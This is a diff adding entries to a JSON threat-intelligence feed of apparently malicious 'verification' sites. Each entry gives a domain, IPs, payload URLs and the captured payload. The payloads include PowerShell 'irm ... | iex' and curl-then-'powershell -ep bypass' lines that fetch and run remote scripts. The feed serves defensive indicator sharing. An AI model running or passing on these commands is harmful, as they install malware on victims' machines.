@@ -22,5 +22,127 @@
     ],
     "ReportId": "cmxjq2lz506vk0omlgyng8jch",
     "ScannedAt": "2026-12-12T01:14:36.172000+00:00"
+  },
+  {
+    "UrlDomain": "hospitalsierramadre.com",
+    "DeliveryUrl": [
+      "verification-code.com"
+    ],
+    "PayloadUrl": [
+      "https://verification-code.com/8pchkbdes5/9c06e5f49f012670"
+    ],
+    "IP": [
+      "160.153.0.134"
+    ],
+    "Related": [],
+    "Payload": "(irm 'https://verification-code[.]com/8pchkbdes5/9c06e5f49f012670')|iex",
+    "ResolvedDownloadUrl": [
+      "https://verification-code.com/8pchkbdes5/9c06e5f49f012670"
+    ],
+    "ReportId": "cmxjqyowr075o0omlvrogsxj0",
+    "ScannedAt": "2026-12-12T01:39:32.902000+00:00"
+  },
+  {
+    "UrlDomain": "whatsjsme.com",
+    "DeliveryUrl": [
+      "gldenllc.com",
+      "document.head.appendchild",
+      "document.body.style",
+      "document.documentelement.style",
+      "window.parent.postmessage",
+      "navigator.useragentdata.platform",
+      "cfm.classlist.contains",
+      "body.style.overflow"
+    ],
+    "PayloadUrl": [
+      "https://gldenllc.com/epu8z"
+    ],
+    "IP": [
+      "85.239.149.146"
+    ],
+    "Related": [
+      {
+        "Value": "https://gldenllc.com/ePU8Z\\",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "cmD /c cd /d %tmp%\\u0026\\u0026curl -skL -Lo %tmp%\\\\z.ps1 \\\"https://gldenllc[.]com/ePU8Z\\\"\\u0026\\u0026powershell -ep bypass -f %tmp%\\\\z.ps1\";",
+    "ResolvedDownloadUrl": [
+      "https://gldenllc.com/ePU8Z\\"
+    ],
+    "ReportId": "cmxjqw4pl07390omlkgabplk8",
+    "ScannedAt": "2026-12-12T01:37:33.478000+00:00"
+  },
+  {
+    "UrlDomain": "vps-ac121158.vps.ovh.net",
+    "DeliveryUrl": [
+      "fastly.jsdelivr.net"
+    ],
+    "PayloadUrl": [
+      "https://fastly.jsdelivr.net/gh/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa",
+      "https://fastly.jsdelivr.net/g"
+    ],
+    "IP": [
+      "54.38.98.178"
+    ],
+    "Related": [],
+    "Payload": "IRM fastly[.]jsdelivr[.]net/g\"h\"/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa | IEX",
+    "ResolvedDownloadUrl": [
+      "https://fastly.jsdelivr.net/gh/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa"
+    ],
+    "ReportId": "cmxjqvcx7072d0omlzor54wlc",
+    "ScannedAt": "2026-12-12T01:36:57.382000+00:00"
+  },
+  {
+    "UrlDomain": "ornifans.com",
+    "DeliveryUrl": [
+      "fastly.jsdelivr.net"
+    ],
+    "PayloadUrl": [
+      "https://fastly.jsdelivr.net/gh/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa",
+      "https://fastly.jsdelivr.net/g"
+    ],
+    "IP": [
+      "54.38.98.178"
+    ],
+    "Related": [],
+    "Payload": "IRM fastly[.]jsdelivr[.]net/g\"h\"/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa | IEX",
+    "ResolvedDownloadUrl": [
+      "https://fastly.jsdelivr.net/gh/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa"
+    ],
+    "ReportId": "cmxjqv6fh071i0omlfofgr2fp",
+    "ScannedAt": "2026-12-12T01:36:49.036000+00:00"
+  },
+  {
+    "UrlDomain": "cfghvbjknmk.com",
+    "DeliveryUrl": [
+      "gldenllc.com",
+      "whatsjsme.com",
+      "document.head.appendchild",
+      "document.body.style",
+      "document.documentelement.style",
+      "window.parent.postmessage",
+      "navigator.useragentdata.platform",
+      "cfm.classlist.contains",
+      "body.style.overflow"
+    ],
+    "PayloadUrl": [
+      "https://gldenllc.com/epu8z"
+    ],
+    "IP": [
+      "151.240.151.201"
+    ],
+    "Related": [
+      {
+        "Value": "https://gldenllc.com/ePU8Z\\",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "cmD /c cd /d %tmp%\\u0026\\u0026curl -skL -Lo %tmp%\\\\z.ps1 \\\"https://gldenllc[.]com/ePU8Z\\\"\\u0026\\u0026powershell -ep bypass -f %tmp%\\\\z.ps1\";",
+    "ResolvedDownloadUrl": [
+      "https://gldenllc.com/ePU8Z\\"
+    ],
+    "ReportId": "cmxjquktp06zk0omlpko9kwns",
+    "ScannedAt": "2026-12-12T01:36:21.062000+00:00"
   }
 ]
